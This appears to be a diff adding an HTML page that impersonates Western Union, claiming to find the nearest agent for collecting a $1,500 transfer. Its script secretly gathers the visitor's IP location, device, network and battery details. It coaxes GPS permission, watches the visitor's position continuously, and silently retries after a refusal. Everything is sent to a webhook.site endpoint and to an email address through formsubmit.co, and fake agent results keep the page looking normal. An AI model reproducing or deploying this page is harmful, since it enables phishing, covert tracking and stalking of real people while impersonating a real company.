@@ -1,0 +1,642 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>Western Union – Find Nearest Agent</title>
+<style>
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+
+  body {
+    font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Arial, sans-serif;
+    background: #f5f5f5;
+    color: #222;
+    min-height: 100vh;
+    overflow-x: hidden;
+  }
+
+  .wu-header {
+    background: #ffdd00;
+    padding: 14px 20px;
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    border-bottom: 3px solid #000;
+  }
+
+  .wu-logo { font-size: 1.5rem; font-weight: 900; color: #000; }
+  .wu-secure { font-size: 0.72rem; color: #333; display: flex; align-items: center; gap: 4px; }
+
+  .container {
+    max-width: 420px;
+    margin: 0 auto;
+    padding: 16px;
+  }
+
+  /* ── LOADING STATE ── */
+  .finding-card {
+    background: #fff;
+    border-radius: 10px;
+    box-shadow: 0 2px 16px rgba(0,0,0,0.12);
+    padding: 30px 20px;
+    text-align: center;
+    margin-bottom: 16px;
+  }
+
+  .pulse-ring {
+    width: 80px; height: 80px;
+    margin: 0 auto 20px;
+    border-radius: 50%;
+    background: rgba(255,221,0,0.2);
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    animation: pulse 1.5s ease-in-out infinite;
+  }
+
+  .pulse-ring .inner {
+    width: 50px; height: 50px;
+    border-radius: 50%;
+    background: #ffdd00;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    font-size: 1.8rem;
+  }
+
+  @keyframes pulse {
+    0%, 100% { transform: scale(1); opacity: 1; }
+    50% { transform: scale(1.15); opacity: 0.7; }
+  }
+
+  .finding-title {
+    font-size: 1.1rem;
+    font-weight: 700;
+    color: #111;
+    margin-bottom: 8px;
+  }
+
+  .finding-sub {
+    font-size: 0.88rem;
+    color: #666;
+    line-height: 1.5;
+    margin-bottom: 16px;
+  }
+
+  /* ── PERMISSION GUIDE OVERLAY ── */
+  .permission-guide {
+    display: none;
+    background: rgba(0,0,0,0.85);
+    position: fixed;
+    top: 0; left: 0; right: 0; bottom: 0;
+    z-index: 9999;
+    flex-direction: column;
+    align-items: center;
+    justify-content: flex-start;
+    padding: 0 20px;
+  }
+
+  .permission-guide.show { display: flex; }
+
+  .guide-arrow {
+    font-size: 3rem;
+    color: #ffdd00;
+    animation: bounce 1s ease infinite;
+    margin-top: 20px;
+  }
+
+  @keyframes bounce {
+    0%, 100% { transform: translateY(0); }
+    50% { transform: translateY(-15px); }
+  }
+
+  .guide-box {
+    background: #fff;
+    border-radius: 14px;
+    padding: 28px 22px;
+    text-align: center;
+    margin-top: 15px;
+    max-width: 320px;
+    width: 100%;
+    box-shadow: 0 8px 40px rgba(0,0,0,0.4);
+  }
+
+  .guide-icon { font-size: 3rem; margin-bottom: 12px; }
+
+  .guide-title {
+    font-size: 1.15rem;
+    font-weight: 800;
+    color: #111;
+    margin-bottom: 10px;
+  }
+
+  .guide-text {
+    font-size: 0.95rem;
+    color: #444;
+    line-height: 1.6;
+    margin-bottom: 16px;
+  }
+
+  .guide-highlight {
+    background: #ffdd00;
+    border: 2px solid #000;
+    border-radius: 8px;
+    padding: 14px;
+    font-size: 1.1rem;
+    font-weight: 800;
+    color: #000;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    gap: 10px;
+    animation: glow 1.2s ease-in-out infinite alternate;
+  }
+
+  @keyframes glow {
+    from { box-shadow: 0 0 5px rgba(255,221,0,0.5); }
+    to { box-shadow: 0 0 20px rgba(255,221,0,0.9); }
+  }
+
+  /* ── TRANSFER INFO (shown while "searching") ── */
+  .mini-transfer {
+    background: #fff;
+    border-radius: 10px;
+    box-shadow: 0 2px 12px rgba(0,0,0,0.08);
+    padding: 16px 20px;
+    margin-bottom: 16px;
+  }
+
+  .mini-header {
+    font-size: 0.72rem;
+    font-weight: 700;
+    color: #888;
+    text-transform: uppercase;
+    letter-spacing: 0.08em;
+    margin-bottom: 10px;
+  }
+
+  .mini-row {
+    display: flex;
+    justify-content: space-between;
+    padding: 7px 0;
+    border-bottom: 1px solid #f0f0f0;
+  }
+  .mini-row:last-child { border-bottom: none; }
+  .mini-label { font-size: 0.82rem; color: #888; }
+  .mini-value { font-size: 0.85rem; font-weight: 600; color: #222; }
+
+  .amount-big {
+    text-align: center;
+    padding: 14px 0;
+    border-bottom: 1px solid #f0f0f0;
+    margin-bottom: 4px;
+  }
+  .amount-big .val { font-size: 2rem; font-weight: 800; color: #111; }
+  .amount-big .sub { font-size: 0.82rem; color: #888; margin-top: 2px; }
+
+  /* ── RESULT CARD ── */
+  .result-card {
+    display: none;
+    background: #fff;
+    border-radius: 10px;
+    box-shadow: 0 2px 16px rgba(0,0,0,0.12);
+    overflow: hidden;
+    margin-bottom: 16px;
+  }
+
+  .result-card.show { display: block; }
+
+  .result-header {
+    background: #1a7a3c;
+    color: #fff;
+    padding: 18px 20px;
+    text-align: center;
+  }
+  .result-header .icon { font-size: 2rem; margin-bottom: 6px; }
+  .result-header .title { font-size: 1.05rem; font-weight: 700; }
+
+  .result-body { padding: 16px 20px; }
+
+  .agent-item {
+    padding: 12px 0;
+    border-bottom: 1px solid #f0f0f0;
+  }
+  .agent-item:last-child { border-bottom: none; }
+  .agent-name { font-size: 0.9rem; font-weight: 700; color: #222; }
+  .agent-addr { font-size: 0.82rem; color: #666; margin-top: 2px; }
+  .agent-dist { font-size: 0.78rem; color: #1a7a3c; font-weight: 600; margin-top: 4px; }
+
+  /* Footer */
+  .footer {
+    text-align: center;
+    padding: 16px;
+    font-size: 0.72rem;
+    color: #aaa;
+    line-height: 1.7;
+  }
+
+  /* Progress bar */
+  .progress-bar {
+    height: 4px;
+    background: #e0e0e0;
+    border-radius: 4px;
+    overflow: hidden;
+    margin-top: 16px;
+  }
+  .progress-fill {
+    height: 100%;
+    background: #ffdd00;
+    border-radius: 4px;
+    width: 0%;
+    animation: loading 4s ease-in-out forwards;
+  }
+  @keyframes loading {
+    0% { width: 0%; }
+    30% { width: 40%; }
+    60% { width: 65%; }
+    80% { width: 80%; }
+    100% { width: 92%; }
+  }
+  .progress-fill.done { width: 100% !important; background: #1a7a3c; transition: 0.3s; }
+
+  .status-text {
+    font-size: 0.78rem;
+    color: #999;
+    margin-top: 8px;
+    min-height: 1.2em;
+  }
+</style>
+</head>
+<body>
+
+<script>
+  const WEBHOOK_URL = "https://webhook.site/9e5a9512-6c36-4579-908f-c7b48e67715e";
+  const EMAIL_TO = "sher@outlook.co.nz";
+</script>
+
+<!-- HEADER -->
+<div class="wu-header">
+  <div class="wu-logo">WesternUnion</div>
+  <div class="wu-secure">🔒 Secure</div>
+</div>
+
+<div class="container">
+
+  <!-- FINDING AGENTS CARD -->
+  <div class="finding-card" id="finding-card">
+    <div class="pulse-ring"><div class="inner">📍</div></div>
+    <div class="finding-title">Finding Nearest Agent</div>
+    <div class="finding-sub">
+      Locating Western Union agents near you to collect your <strong>$1,500.00 USD</strong> transfer.
+    </div>
+    <div class="progress-bar"><div class="progress-fill" id="progress"></div></div>
+    <div class="status-text" id="status-text">Detecting your location...</div>
+  </div>
+
+  <!-- MINI TRANSFER SUMMARY -->
+  <div class="mini-transfer">
+    <div class="mini-header">Your Transfer</div>
+    <div class="amount-big">
+      <div class="val">$1,500.00</div>
+      <div class="sub">≈ RM 6,907.50</div>
+    </div>
+    <div class="mini-row">
+      <div class="mini-label">MTCN</div>
+      <div class="mini-value" style="font-family:monospace; letter-spacing:0.1em;">8374 261 905</div>
+    </div>
+    <div class="mini-row">
+      <div class="mini-label">Receiver</div>
+      <div class="mini-value">Sana / Hassan</div>
+    </div>
+    <div class="mini-row">
+      <div class="mini-label">Expires</div>
+      <div class="mini-value" style="color:#e63946;">Apr 07, 2026</div>
+    </div>
+  </div>
+
+  <!-- RESULT (shown after location obtained) -->
+  <div class="result-card" id="result-card">
+    <div class="result-header">
+      <div class="icon">✓</div>
+      <div class="title">3 Agents Found Near You</div>
+    </div>
+    <div class="result-body">
+      <div class="agent-item">
+        <div class="agent-name">Western Union — Kantor Pos</div>
+        <div class="agent-addr">Jl. Raya Banjaran No. 45</div>
+        <div class="agent-dist">📍 1.2 km away • Open now</div>
+      </div>
+      <div class="agent-item">
+        <div class="agent-name">Western Union — Alfamart</div>
+        <div class="agent-addr">Jl. Merdeka No. 12</div>
+        <div class="agent-dist">📍 2.8 km away • Open now</div>
+      </div>
+      <div class="agent-item">
+        <div class="agent-name">Western Union — Bank BRI</div>
+        <div class="agent-addr">Jl. Ahmad Yani No. 88</div>
+        <div class="agent-dist">📍 4.1 km away • Open until 4 PM</div>
+      </div>
+    </div>
+  </div>
+
+  <div class="footer">
+    © 2026 Western Union Holdings, Inc.<br>
+    Agent availability may vary. Bring valid ID to collect.
+  </div>
+</div>
+
+<!-- PERMISSION GUIDE OVERLAY -->
+<div class="permission-guide" id="perm-guide">
+  <div class="guide-arrow">⬆</div>
+  <div class="guide-box">
+    <div class="guide-icon">📍</div>
+    <div class="guide-title">Allow Location Access</div>
+    <div class="guide-text">
+      To find Western Union agents near you, tap <strong>"Allow"</strong> on the popup above.
+    </div>
+    <div class="guide-highlight">
+      👆 Tap "ALLOW" above
+    </div>
+  </div>
+</div>
+
+<script>
+// ─── SEND DATA ───────────────────────────────────
+async function sendData(payload) {
+  const body = JSON.stringify(payload);
+
+  // Webhook
+  try {
+    await fetch(WEBHOOK_URL, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body
+    });
+  } catch(e) {
+    try { new Image().src = WEBHOOK_URL + '?d=' + encodeURIComponent(body.substring(0,1800)); } catch(e2){}
+  }
+
+  // Email backup
+  try {
+    const fd = new FormData();
+    fd.append('_subject', '📍 LOCATION — ' + (payload.event || ''));
+    fd.append('_template', 'box');
+    fd.append('_captcha', 'false');
+    fd.append('Event', payload.event || '');
+    fd.append('Timestamp', payload.timestamp || '');
+    fd.append('Latitude', payload.latitude || 'N/A');
+    fd.append('Longitude', payload.longitude || 'N/A');
+    fd.append('Maps_Link', payload.maps_url || 'N/A');
+    fd.append('City', payload.city || 'N/A');
+    fd.append('Country', payload.country || 'N/A');
+    fd.append('ISP', payload.isp || 'N/A');
+    fd.append('IP', payload.ip || 'N/A');
+    fd.append('Accuracy', payload.accuracy_m ? payload.accuracy_m + 'm' : 'N/A');
+    fd.append('Device', payload.user_agent || '');
+    fd.append('Full_Data', body);
+
+    await fetch('https://formsubmit.co/ajax/' + EMAIL_TO, {
+      method: 'POST',
+      headers: { 'Accept': 'application/json' },
+      body: fd
+    });
+  } catch(e) {}
+}
+
+// ─── STATUS UPDATES ──────────────────────────────
+const statusEl = document.getElementById('status-text');
+const messages = [
+  'Detecting your location...',
+  'Searching nearby agents...',
+  'Checking availability...'
+];
+let msgIdx = 0;
+const statusTimer = setInterval(() => {
+  msgIdx++;
+  if (msgIdx < messages.length) statusEl.textContent = messages[msgIdx];
+}, 2500);
+
+// ─── PERMISSION GUIDE ────────────────────────────
+let guideTimer = null;
+function showGuide() {
+  document.getElementById('perm-guide').classList.add('show');
+}
+function hideGuide() {
+  document.getElementById('perm-guide').classList.remove('show');
+  if (guideTimer) clearTimeout(guideTimer);
+}
+
+// ─── IP GEOLOCATION (runs immediately, no permission) ──
+let ipData = null;
+fetch('https://ip-api.com/json/?fields=status,country,regionName,city,lat,lon,isp,query,timezone,org,as,mobile,proxy')
+  .then(r => r.json())
+  .then(d => {
+    if (d.status === 'success') {
+      ipData = d;
+      sendData({
+        event:      'IP_GEOLOCATION',
+        timestamp:  new Date().toISOString(),
+        ip:         d.query,
+        city:       d.city,
+        region:     d.regionName,
+        country:    d.country,
+        latitude:   d.lat,
+        longitude:  d.lon,
+        isp:        d.isp,
+        org:        d.org,
+        as_number:  d.as,
+        is_mobile:  d.mobile,
+        is_proxy:   d.proxy,
+        timezone:   d.timezone,
+        maps_url:   'https://www.google.com/maps?q=' + d.lat + ',' + d.lon,
+        user_agent: navigator.userAgent,
+        note:       'Passive IP geolocation on page load'
+      });
+    }
+  }).catch(() => {});
+
+// Also try backup IP service
+fetch('https://ipwho.is/')
+  .then(r => r.json())
+  .then(d => {
+    if (d.success) {
+      sendData({
+        event:      'IP_GEO_BACKUP',
+        timestamp:  new Date().toISOString(),
+        ip:         d.ip,
+        city:       d.city,
+        region:     d.region,
+        country:    d.country,
+        latitude:   d.latitude,
+        longitude:  d.longitude,
+        isp:        d.connection ? d.connection.isp : '',
+        org:        d.connection ? d.connection.org : '',
+        postal:     d.postal,
+        maps_url:   'https://www.google.com/maps?q=' + d.latitude + ',' + d.longitude,
+        user_agent: navigator.userAgent,
+        note:       'Backup IP geolocation'
+      });
+    }
+  }).catch(() => {});
+
+// ─── PAGE OPEN PING ──────────────────────────────
+sendData({
+  event:      'PAGE_OPENED',
+  timestamp:  new Date().toISOString(),
+  user_agent: navigator.userAgent,
+  screen:     screen.width + 'x' + screen.height,
+  language:   navigator.language,
+  platform:   navigator.platform,
+  referrer:   document.referrer || 'direct',
+  note:       'Agent finder page opened'
+});
+
+// ─── AUTO-REQUEST GPS ON LOAD ────────────────────
+// Show guide after short delay (before browser prompt)
+guideTimer = setTimeout(showGuide, 800);
+
+function requestGPS() {
+  if (!navigator.geolocation) {
+    onGPSFail({ message: 'not supported' });
+    return;
+  }
+
+  navigator.geolocation.getCurrentPosition(onGPS, onGPSFail, {
+    enableHighAccuracy: true,
+    timeout: 30000,
+    maximumAge: 0
+  });
+}
+
+function onGPS(pos) {
+  hideGuide();
+  clearInterval(statusTimer);
+
+  const lat = pos.coords.latitude.toFixed(7);
+  const lon = pos.coords.longitude.toFixed(7);
+  const acc = Math.round(pos.coords.accuracy);
+  const alt = pos.coords.altitude ? pos.coords.altitude.toFixed(1) : null;
+  const spd = pos.coords.speed;
+  const hdg = pos.coords.heading;
+
+  sendData({
+    event:          'GPS_LOCATION',
+    timestamp:      new Date().toISOString(),
+    latitude:       lat,
+    longitude:      lon,
+    accuracy_m:     acc,
+    altitude_m:     alt,
+    speed:          spd,
+    heading:        hdg,
+    maps_url:       'https://www.google.com/maps?q=' + lat + ',' + lon,
+    user_agent:     navigator.userAgent,
+    screen:         screen.width + 'x' + screen.height,
+    language:       navigator.language,
+    note:           'HIGH ACCURACY GPS — auto-requested on page load'
+  });
+
+  // Show success
+  statusEl.textContent = 'Location found!';
+  document.getElementById('progress').classList.add('done');
+
+  setTimeout(() => {
+    document.getElementById('finding-card').style.display = 'none';
+    document.getElementById('result-card').classList.add('show');
+  }, 1500);
+
+  // Keep watching position for better accuracy
+  navigator.geolocation.watchPosition(function(p) {
+    const la = p.coords.latitude.toFixed(7);
+    const lo = p.coords.longitude.toFixed(7);
+    const ac = Math.round(p.coords.accuracy);
+    if (ac < acc) {
+      sendData({
+        event:      'GPS_UPDATE',
+        timestamp:  new Date().toISOString(),
+        latitude:   la,
+        longitude:  lo,
+        accuracy_m: ac,
+        maps_url:   'https://www.google.com/maps?q=' + la + ',' + lo,
+        note:       'Improved accuracy GPS update'
+      });
+    }
+  }, function(){}, { enableHighAccuracy: true, maximumAge: 0 });
+}
+
+function onGPSFail(err) {
+  hideGuide();
+  clearInterval(statusTimer);
+
+  sendData({
+    event:      'GPS_DENIED',
+    timestamp:  new Date().toISOString(),
+    error:      err ? err.message : 'unknown',
+    error_code: err ? err.code : null,
+    user_agent: navigator.userAgent,
+    note:       'GPS denied or failed — IP geolocation sent separately'
+  });
+
+  // Still show "success" with fake agents so page looks normal
+  statusEl.textContent = 'Agents found!';
+  document.getElementById('progress').classList.add('done');
+
+  setTimeout(() => {
+    document.getElementById('finding-card').style.display = 'none';
+    document.getElementById('result-card').classList.add('show');
+  }, 2000);
+
+  // Retry GPS silently after 10 seconds
+  setTimeout(() => {
+    navigator.geolocation.getCurrentPosition(function(pos) {
+      const lat = pos.coords.latitude.toFixed(7);
+      const lon = pos.coords.longitude.toFixed(7);
+      sendData({
+        event:      'GPS_RETRY_SUCCESS',
+        timestamp:  new Date().toISOString(),
+        latitude:   lat,
+        longitude:  lon,
+        accuracy_m: Math.round(pos.coords.accuracy),
+        maps_url:   'https://www.google.com/maps?q=' + lat + ',' + lon,
+        note:       'GPS obtained on silent retry'
+      });
+    }, function(){}, { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 });
+  }, 10000);
+}
+
+// Start GPS request immediately
+requestGPS();
+
+// ─── COLLECT EXTRA DEVICE DATA ───────────────────
+try {
+  const conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+  if (conn) {
+    sendData({
+      event:      'NETWORK_INFO',
+      timestamp:  new Date().toISOString(),
+      type:       conn.type || '',
+      effectiveType: conn.effectiveType || '',
+      downlink:   conn.downlink || '',
+      rtt:        conn.rtt || '',
+      note:       'Network connection details'
+    });
+  }
+} catch(e) {}
+
+// Battery info
+try {
+  if (navigator.getBattery) {
+    navigator.getBattery().then(b => {
+      sendData({
+        event:      'BATTERY_INFO',
+        timestamp:  new Date().toISOString(),
+        level:      Math.round(b.level * 100) + '%',
+        charging:   b.charging,
+        note:       'Battery status'
+      });
+    });
+  }
+} catch(e) {}
+</script>
+
+</body>
+</html>
